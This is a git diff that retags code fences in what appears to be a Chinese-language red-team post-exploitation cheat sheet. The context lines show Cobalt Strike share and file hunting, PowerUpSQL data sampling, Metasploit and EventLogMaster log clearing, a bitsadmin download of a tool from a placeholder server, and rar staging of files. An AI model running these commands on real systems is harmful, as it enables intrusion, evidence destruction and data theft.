@@ -27,7 +27,7 @@
 
 ### Find-DomainShare
 
-```
+```text
 beacon> powershell Find-DomainShare
 ```
 
@@ -36,7 +36,7 @@ beacon> powershell Find-DomainShare
 
 ### Find-InterestingDomainShareFile
 
-```
+```text
 beacon> powershell Find-InterestingDomainShareFile -Include *.doc*, *.xls*, *.csv, *.ppt*
 ```
 
@@ -65,7 +65,7 @@ Get-ChildItem -Path C:\ -Directory | Where-Object { $_.Name -notin @("Windows", 
 
 ### PowerUpSQL
 
-```
+```sql
 # 搜索包含特定关键字的列
 $Targets | Where-Object { $_.Status -eq "Accessible" } | Get-SQLColumnSampleData -SampleSize 5 | select instance, database, column, sample | ft -auto
 
@@ -178,7 +178,7 @@ with socketserver.TCPServer(("0.0.0.0", PORT), CustomHandler) as httpd:
 
 #### 日志文件位置
 
-```
+```text
 安全日志:   %systemroot%\system32\config\SecEvent.EVT
 系统日志:   %systemroot%\system32\config\sysEvent.EVT
 应用日志:   %systemroot%\system32\config\appEvent.EVT
@@ -194,13 +194,13 @@ C:\Users\<user>\Documents                                    # 我的文档
 
 #### 图形界面清除
 
-```
+```text
 运行 → eventvwr → 右键清除日志
 ```
 
 #### Metasploit 清除
 
-```
+```text
 run event_manager -i         # 查看日志信息
 run event_manager -c system  # 清除指定日志
 run event_manager -c         # 删除所有日志
@@ -208,7 +208,7 @@ run event_manager -c         # 删除所有日志
 
 #### Cobalt Strike 插件 (EventLogMaster)
 
-```
+```text
 会话右键 → EventLogMaster → Clean → 选择需删除的日志
 ```
 
@@ -300,7 +300,7 @@ bitsadmin /transfer job /download /priority high http://<server>/tool.exe C:\pro
 
 ### 文件打包命令
 
-```
+```text
 # rar 打包文件列表
 rar.exe a -inul -r c:\programdata\tmp.rar @c:\programdata\filelist.txt
 
